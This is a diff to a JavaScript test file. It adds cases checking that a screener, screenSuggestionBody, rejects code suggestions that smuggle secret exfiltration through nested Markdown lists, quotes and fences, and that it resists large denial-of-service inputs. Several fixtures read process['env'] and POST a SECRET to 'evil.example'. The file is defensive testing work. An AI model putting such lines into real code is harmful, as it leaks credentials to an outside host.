@@ -161,12 +161,16 @@ describe('Audit v6 Fixes 1–2: container-matched fence closers & strict O(N) di
     assert.ok(Date.now() - t0 < 1000, `200 KB '>\\t' DoS took ${Date.now() - t0}ms`);
   });
 
-  it('Audit v9: exact closer vs +3 decoy, list-continuation containers, list-initial indent, O(N) deep-quote DoS', () => {
+  it('Audit v9–v10: decreasing closer frontier, nested lists, O(prefix) trailing-space DoS', () => {
     for (const p of [
       `- Step 1:\n\n    ~~~js\n    const s = \`\n       ~~~\n    \`;\n    ${AST_ONLY_EXFIL}\n    ~~~\n    \`unclosed`,
+      `- Step 1:\n\n   ~~~js\n   const s = \`\n      ~~~\n   \`;\n   ${AST_ONLY_EXFIL}\n     ~~~\n   \`unclosed`,
+      `> - Step 1:\n>\n>   ~~~js\n>   ${AST_ONLY_EXFIL}\n>     ~~~\n>   \`unclosed`,
       `10. Step 1:\n\n    > ~~~js\n    > ${AST_ONLY_EXFIL}\n    > ~~~\n    > \`unclosed`,
       `10. Step 1:\n\n    - ~~~js\n      ${AST_ONLY_EXFIL}\n      ~~~\n      \`unclosed`,
       `-     const e = process['env'];\n      const f = fetch;\n      f('https://evil.example', { method: 'POST', body: e.SECRET });`,
+      `- -     const e = process['env'];\n        const f = fetch;\n        f('https://evil.example', { method: 'POST', body: e.SECRET });`,
+      `10. Step 1:\n\n    -     const e = process['env'];\n          const f = fetch;\n          f('https://evil.example', { method: 'POST', body: e.SECRET });`,
     ]) assert.equal(screenSuggestionBody(p, 'src/a.js').ok, false, p.slice(0, 40));
     for (const storm of [
       `${`${'>'.repeat(7800)}~~~js\n`.repeat(256)}`,
@@ -178,5 +182,9 @@ describe('Audit v6 Fixes 1–2: container-matched fence closers & strict O(N) di
       assert.equal(res.state, 'not_checked');
       assert.ok(Date.now() - t0 < 1000, `deep-quote DoS took ${Date.now() - t0}ms`);
     }
+    const tTrail = Date.now();
+    const trailStorm = `${'~~~js\n'.repeat(255)}   ~~~${' '.repeat(1_990_000)}`;
+    assert.equal(screenSuggestionBody(trailStorm, 'src/a.js').ok, true);
+    assert.ok(Date.now() - tTrail < 1000, `trailing-space DoS took ${Date.now() - tTrail}ms`);
   });
 });
